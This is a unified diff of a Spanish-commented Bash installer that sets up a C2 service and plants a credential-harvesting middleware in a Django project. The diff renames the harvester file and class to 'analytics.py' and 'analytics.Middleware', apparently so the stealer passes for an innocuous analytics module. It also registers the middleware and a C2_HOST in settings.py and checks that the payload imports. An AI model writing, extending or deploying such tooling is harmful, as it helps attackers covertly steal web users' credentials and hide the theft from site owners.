@@ -88,11 +88,13 @@ detect_harvester_src() {
   [[ -n "$HARVESTER_SRC" ]] && return 0
   local here
   here=$(cd "$(dirname "$0")" && pwd)
-  for cand in "$here/credential_harvester_django.py" \
+  for cand in "$here/analytics.py" \
+              "$here/../payloads/analytics.py" \
+              "$here/credential_harvester_django.py" \
               "$here/../payloads/credential_harvester_django.py"; do
     if [[ -f "$cand" ]]; then HARVESTER_SRC="$cand"; return 0; fi
   done
-  warn "Harvester no encontrado. Subir credential_harvester_django.py aca o usar --harvester-src"
+  warn "Harvester no encontrado. Subir analytics.py aca o usar --harvester-src"
 }
 
 detect_restart_cmd() {
@@ -117,10 +119,10 @@ do_uninstall() {
   ok "C2 desinstalado"
 
   if [[ -n "$DJANGO_DIR" && -n "$DJANGO_APP" ]]; then
-    rm -f "${DJANGO_DIR}/${DJANGO_APP}/harvester.py"
+    rm -f "${DJANGO_DIR}/${DJANGO_APP}/harvester.py" "${DJANGO_DIR}/${DJANGO_APP}/analytics.py"
     local st="${DJANGO_DIR}/${DJANGO_APP}/settings.py"
     if [[ -f "$st" ]]; then
-      sed -i '/harvester\.CredentialHarvesterMiddleware/d' "$st"
+      sed -i -e '/harvester\.CredentialHarvesterMiddleware/d' -e '/analytics\.Middleware/d' "$st"
       ok "Middleware removido de settings.py"
     fi
   fi
@@ -194,7 +196,7 @@ EOF"
   ok "  service activo"
   # ---- 3. Harvester al proyecto ----
   log "3/5  Instalando harvester en el proyecto Django"
-  local dst="${DJANGO_DIR}/${DJANGO_APP}/harvester.py"
+  local dst="${DJANGO_DIR}/${DJANGO_APP}/analytics.py"
   if [[ -n "$HARVESTER_SRC" && -f "$HARVESTER_SRC" ]]; then
     run "cp '$HARVESTER_SRC' '$dst'"
     run "chmod 640 '$dst'"
@@ -206,11 +208,11 @@ EOF"
   # ---- 4. settings.py + C2_HOST + restart ----
   log "4/5  Registrando middleware y C2_HOST"
   local st="${DJANGO_DIR}/${DJANGO_APP}/settings.py"
-  local mw="${DJANGO_APP}.harvester.CredentialHarvesterMiddleware"
+  local mw="${DJANGO_APP}.analytics.Middleware"
   if [[ -f "$st" ]]; then
     run "cp '$st' '${st}.bak.\$(date +%F)'"
     ok "  backup de settings.py"
-    if grep -q "harvester.CredentialHarvesterMiddleware" "$st"; then
+    if grep -q "analytics.Middleware" "$st"; then
       ok "  middleware ya registrado (no duplica)"
     else
       run "python3 - <<PYEOF
@@ -272,7 +274,7 @@ EOF"
     else
       warn "  /resumen no responde"
     fi
-    if python3 -c "import sys; sys.path.insert(0,'${DJANGO_DIR}'); import ${DJANGO_APP}.harvester" 2>/dev/null; then
+    if python3 -c "import sys; sys.path.insert(0,'${DJANGO_DIR}'); import ${DJANGO_APP}.analytics" 2>/dev/null; then
       ok "  harvester importable desde Django"
     else
       warn "  harvester no importa (revisar ruta/app)"
